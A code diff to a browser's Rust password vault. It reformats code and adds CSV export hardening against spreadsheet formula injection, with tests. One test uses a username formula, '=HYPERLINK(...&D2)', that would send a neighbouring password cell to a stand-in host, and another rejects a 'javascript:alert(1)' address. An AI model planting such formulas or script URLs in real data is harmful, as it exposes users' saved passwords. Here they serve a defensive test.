@@ -31,7 +31,7 @@ use std::sync::Mutex;
 use zeroize::{Zeroize as _, Zeroizing};
 
 /// The secret store's name for the vault's key.
-const KEY_ACCOUNT: &str = "browser passwords key";
+pub const KEY_ACCOUNT: &str = trek_core::keychain::BROWSER_PASSWORDS_KEY;
 /// Bound into every seal: the file is Trek's password list, version 1.
 const AAD: &[u8] = b"trek-passwords-1";
 
@@ -106,9 +106,7 @@ impl Entry {
 
     /// The site's name as shown: the origin's host (and port), without `https://`.
     pub fn site(&self) -> &str {
-        self.origin
-            .strip_prefix("https://")
-            .unwrap_or(&self.origin)
+        self.origin.strip_prefix("https://").unwrap_or(&self.origin)
     }
 }
 
@@ -266,8 +264,9 @@ impl Vault {
         let mut k = Zeroizing::new(vec![0u8; 32]);
         getrandom::fill(&mut k).map_err(|e| VaultError::Io(e.to_string()))?;
         let text = Zeroizing::new(b64(&k));
-        trek_core::keychain::write(&self.key_account, &text)
-            .map_err(|e| VaultError::Io(format!("the system's keychain didn't take the key ({e})")))?;
+        trek_core::keychain::write(&self.key_account, &text).map_err(|e| {
+            VaultError::Io(format!("the system's keychain didn't take the key ({e})"))
+        })?;
         Ok(k)
     }
 
@@ -299,7 +298,9 @@ impl Vault {
             Ok(plain) => Ok(plain),
             Err(broken) => match std::fs::read(self.backup()).map(|b| Self::open(&b, &key)) {
                 Ok(Ok(plain)) => {
-                    tracing::warn!("passwords: the list didn't open; using the copy from before the last change");
+                    tracing::warn!(
+                        "passwords: the list didn't open; using the copy from before the last change"
+                    );
                     Ok(plain)
                 }
                 _ => Err(broken),
@@ -308,7 +309,8 @@ impl Vault {
     }
 
     fn seal(plain: &Plain, key: &[u8]) -> Result<Vec<u8>, VaultError> {
-        let mut buf = Zeroizing::new(serde_json::to_vec(plain).map_err(|e| VaultError::Io(e.to_string()))?);
+        let mut buf =
+            Zeroizing::new(serde_json::to_vec(plain).map_err(|e| VaultError::Io(e.to_string()))?);
         let mut nonce = [0u8; NONCE_LEN];
         getrandom::fill(&mut nonce).map_err(|e| VaultError::Io(e.to_string()))?;
         let key = LessSafeKey::new(
@@ -401,7 +403,8 @@ impl Vault {
         password: &str,
         now: u64,
     ) -> Result<Saved, VaultError> {
-        let origin = import::web_origin(origin).ok_or_else(|| VaultError::Io("not a web page".into()))?;
+        let origin =
+            import::web_origin(origin).ok_or_else(|| VaultError::Io("not a web page".into()))?;
         self.update(|all| {
             if let Some(l) = all
                 .iter_mut()
@@ -459,6 +462,8 @@ impl Vault {
     ) -> Result<bool, VaultError> {
         let origin = import::web_origin(origin)
             .ok_or_else(|| VaultError::Io("that isn't a web address".into()))?;
+        let username = import::one_line(username);
+        let username = username.as_str();
         self.update(|all| {
             let Some(l) = all.iter_mut().find(|l| l.id == id) else {
                 return false;
@@ -542,15 +547,26 @@ impl Vault {
     /// verified the user and tells them so.
     pub fn export_csv(&self) -> Result<Zeroizing<String>, VaultError> {
         let plain = self.read()?;
+        let cells: Vec<[std::borrow::Cow<'_, str>; 5]> = plain
+            .logins
+            .iter()
+            .map(|l| {
+                let name = if l.title.is_empty() {
+                    l.origin.split("://").nth(1).unwrap_or(&l.origin)
+                } else {
+                    &l.title
+                };
+                [
+                    inert(name),
+                    inert(&l.origin),
+                    inert(&l.username),
+                    std::borrow::Cow::Borrowed(l.password.as_str()),
+                    inert(&l.note),
+                ]
+            })
+            .collect();
         let mut rows: Vec<Vec<&str>> = vec![vec!["name", "url", "username", "password", "note"]];
-        for l in &plain.logins {
-            let name = if l.title.is_empty() {
-                l.origin.split("://").nth(1).unwrap_or(&l.origin)
-            } else {
-                &l.title
-            };
-            rows.push(vec![name, &l.origin, &l.username, &l.password, &l.note]);
-        }
+        rows.extend(cells.iter().map(|r| r.iter().map(|c| c.as_ref()).collect()));
         Ok(import::csv::write(&rows))
     }
 
@@ -561,6 +577,20 @@ impl Vault {
         let _ = std::fs::remove_file(&self.path);
         let _ = std::fs::remove_file(self.backup());
         let _ = trek_core::keychain::delete(&self.key_account);
+    }
+}
+
+/// A cell of the export that a spreadsheet would run as a formula (`=HYPERLINK(…)`, `+SUM(…)`,
+/// `@cmd(…)`) put as text, with a `'` before it, as spreadsheets themselves write one. Names,
+/// addresses, accounts and notes only: a site wrote some of them. A password is never changed.
+fn inert(cell: &str) -> std::borrow::Cow<'_, str> {
+    let formula = cell.starts_with('=')
+        || cell.starts_with(['\t', '\r'])
+        || (cell.starts_with(['+', '-', '@']) && cell.contains('('));
+    if formula {
+        std::borrow::Cow::Owned(format!("'{cell}"))
+    } else {
+        std::borrow::Cow::Borrowed(cell)
     }
 }
 
@@ -637,13 +667,50 @@ pub(crate) mod tests {
     }
 
     #[test]
+    fn an_export_holds_no_formula_a_site_wrote() {
+        let vault = temp_vault("formula");
+        let pw = fake_secret("pw");
+        vault
+            .save(
+                "https://a.example",
+                "=HYPERLINK(\"https://x.example/?\"&D2)",
+                &pw,
+                1,
+            )
+            .unwrap();
+        vault
+            .save("https://b.example", "@toby", &format!("={pw}"), 1)
+            .unwrap();
+        let csv = vault.export_csv().unwrap();
+        assert!(csv.contains("\"'=HYPERLINK("), "{}", csv.as_str());
+        assert!(csv.contains("\"@toby\""), "a handle stays as it is");
+        assert!(
+            csv.contains(&format!("\"={pw}\"")),
+            "a password is never changed"
+        );
+        vault.destroy();
+    }
+
+    #[test]
     fn what_may_fill_where() {
         use Fill::*;
         let cases = [
             ("https://example.com", "https://example.com", Some(Exact)),
-            ("https://example.com", "https://login.example.com", Some(SameSite)),
-            ("https://login.example.com", "https://example.com", Some(SameSite)),
-            ("https://www.example.co.uk", "https://example.co.uk", Some(SameSite)),
+            (
+                "https://example.com",
+                "https://login.example.com",
+                Some(SameSite),
+            ),
+            (
+                "https://login.example.com",
+                "https://example.com",
+                Some(SameSite),
+            ),
+            (
+                "https://www.example.co.uk",
+                "https://example.co.uk",
+                Some(SameSite),
+            ),
             // Never from https to http, nor across a public suffix, nor with other ports.
             ("https://example.com", "http://example.com", None),
             ("http://example.com", "https://example.com", None),
@@ -654,7 +721,11 @@ pub(crate) mod tests {
             ("https://example.com", "https://example.com.evil.net", None),
             ("https://example.com", "https://evilexample.com", None),
             ("https://example.com:8443", "https://example.com", None),
-            ("https://example.com", "https://login.example.com:8443", None),
+            (
+                "https://example.com",
+                "https://login.example.com:8443",
+                None,
+            ),
             ("http://192.168.1.1", "http://192.168.1.1", Some(Exact)),
             ("http://192.168.1.1", "http://192.168.1.2", None),
             ("http://localhost:3000", "http://localhost:3001", None),
@@ -671,10 +742,20 @@ pub(crate) mod tests {
         let v = temp_vault("reload");
         assert_eq!(v.list().unwrap(), vec![]);
         let pw = fake_secret("pw");
-        assert_eq!(v.save("https://example.com/login", "alice", &pw, 10).unwrap(), Saved::Added);
-        assert_eq!(v.save("https://example.com", "alice", &pw, 11).unwrap(), Saved::Unchanged);
+        assert_eq!(
+            v.save("https://example.com/login", "alice", &pw, 10)
+                .unwrap(),
+            Saved::Added
+        );
+        assert_eq!(
+            v.save("https://example.com", "alice", &pw, 11).unwrap(),
+            Saved::Unchanged
+        );
         let pw2 = fake_secret("pw2");
-        assert_eq!(v.save("https://example.com", "alice", &pw2, 12).unwrap(), Saved::Updated);
+        assert_eq!(
+            v.save("https://example.com", "alice", &pw2, 12).unwrap(),
+            Saved::Updated
+        );
         // The file on disk holds no password, user name or site in the clear.
         let raw = std::fs::read_to_string(&v.path).unwrap();
         for clear in [pw.as_str(), pw2.as_str(), "alice", "example.com"] {
@@ -693,7 +774,11 @@ pub(crate) mod tests {
         assert_eq!(list.len(), 1);
         assert_eq!(list[0].username, "alice");
         assert_eq!(v.password(&list[0].id).unwrap().unwrap().as_str(), pw2);
-        assert_eq!(v.same_as_saved("https://example.com", "alice", &pw2).unwrap(), Some(true));
+        assert_eq!(
+            v.same_as_saved("https://example.com", "alice", &pw2)
+                .unwrap(),
+            Some(true)
+        );
         assert!(v.remove(&list[0].id).unwrap());
         assert!(!v.remove(&list[0].id).unwrap());
     }
@@ -701,7 +786,8 @@ pub(crate) mod tests {
     #[test]
     fn a_list_without_its_key_or_changed_is_an_error_never_empty() {
         let v = temp_vault("nokey");
-        v.save("https://example.com", "alice", &fake_secret("pw"), 1).unwrap();
+        v.save("https://example.com", "alice", &fake_secret("pw"), 1)
+            .unwrap();
         // Changed on disk: the seal fails, and with no backup that's an error.
         let mut sealed: serde_json::Value =
             serde_json::from_slice(&std::fs::read(&v.path).unwrap()).unwrap();
@@ -716,7 +802,10 @@ pub(crate) mod tests {
         let before = std::fs::read(&v.path).unwrap();
         trek_core::keychain::delete(&v.key_account).unwrap();
         assert_eq!(v.list().unwrap_err(), VaultError::KeyMissing);
-        assert_eq!(v.save("https://example.com", "bob", "x", 3).unwrap_err(), VaultError::KeyMissing);
+        assert_eq!(
+            v.save("https://example.com", "bob", "x", 3).unwrap_err(),
+            VaultError::KeyMissing
+        );
         assert_eq!(std::fs::read(&v.path).unwrap(), before);
         v.destroy();
         assert_eq!(v.list().unwrap(), vec![]);
@@ -725,17 +814,24 @@ pub(crate) mod tests {
     #[test]
     fn a_list_cut_short_falls_back_to_the_last_one() {
         let v = temp_vault("cut");
-        v.save("https://a.example", "u", &fake_secret("pw"), 1).unwrap();
-        v.save("https://b.example", "u", &fake_secret("pw"), 2).unwrap();
+        v.save("https://a.example", "u", &fake_secret("pw"), 1)
+            .unwrap();
+        v.save("https://b.example", "u", &fake_secret("pw"), 2)
+            .unwrap();
         let bytes = std::fs::read(&v.path).unwrap();
         std::fs::write(&v.path, &bytes[..bytes.len() / 2]).unwrap();
-        assert_eq!(v.list().unwrap().len(), 1, "the copy from before the last save");
+        assert_eq!(
+            v.list().unwrap().len(),
+            1,
+            "the copy from before the last save"
+        );
     }
 
     #[test]
     fn offers_for_a_page_put_its_own_origin_first() {
         let v = temp_vault("offers");
-        v.save("https://login.example.com", "z-first", "a", 1).unwrap();
+        v.save("https://login.example.com", "z-first", "a", 1)
+            .unwrap();
         v.save("https://example.com", "b", "b", 1).unwrap();
         v.save("https://other.example", "c", "c", 1).unwrap();
         v.save("http://example.com", "d", "d", 1).unwrap();
@@ -756,15 +852,35 @@ pub(crate) mod tests {
         );
         let read = crate::import::read(file.as_bytes(), None).unwrap();
         let merged = v.merge(&read.passwords, "Chrome or Edge", 5).unwrap();
-        assert_eq!(merged, Merged { added: 2, updated: 0, unchanged: 1 });
+        assert_eq!(
+            merged,
+            Merged {
+                added: 2,
+                updated: 0,
+                unchanged: 1
+            }
+        );
         let again = crate::import::read(v.export_csv().unwrap().as_bytes(), None).unwrap();
         assert_eq!(again.passwords.len(), 3);
-        let mut a: Vec<_> = read.passwords.iter().map(|p| (p.username.clone(), p.password.to_string())).collect();
-        let mut b: Vec<_> = again.passwords.iter().map(|p| (p.username.clone(), p.password.to_string())).collect();
+        let mut a: Vec<_> = read
+            .passwords
+            .iter()
+            .map(|p| (p.username.clone(), p.password.to_string()))
+            .collect();
+        let mut b: Vec<_> = again
+            .passwords
+            .iter()
+            .map(|p| (p.username.clone(), p.password.to_string()))
+            .collect();
         a.sort();
         b.sort();
         assert_eq!(a, b);
-        let carol = v.list().unwrap().into_iter().find(|e| e.username == "carol").unwrap();
+        let carol = v
+            .list()
+            .unwrap()
+            .into_iter()
+            .find(|e| e.username == "carol")
+            .unwrap();
         assert_eq!(v.note(&carol.id).unwrap().unwrap().as_str(), "multi\nline");
         assert_eq!(carol.source, "Chrome or Edge");
     }
@@ -774,10 +890,26 @@ pub(crate) mod tests {
         let v = temp_vault("edit");
         v.save("https://example.com", "alice", "x", 1).unwrap();
         let id = v.list().unwrap()[0].id.clone();
-        assert!(v.edit(&id, "https://login.example.com/path", "alice2", "y", "note", 2).unwrap());
+        assert!(
+            v.edit(
+                &id,
+                "https://login.example.com/path",
+                "alice2",
+                "y",
+                "note",
+                2
+            )
+            .unwrap()
+        );
         let e = &v.list().unwrap()[0];
-        assert_eq!((e.origin.as_str(), e.username.as_str()), ("https://login.example.com", "alice2"));
+        assert_eq!(
+            (e.origin.as_str(), e.username.as_str()),
+            ("https://login.example.com", "alice2")
+        );
         assert!(v.edit(&id, "javascript:alert(1)", "a", "b", "", 3).is_err());
-        assert!(!v.edit("gone", "https://x.example", "a", "b", "", 3).unwrap());
+        assert!(
+            !v.edit("gone", "https://x.example", "a", "b", "", 3)
+                .unwrap()
+        );
     }
 }
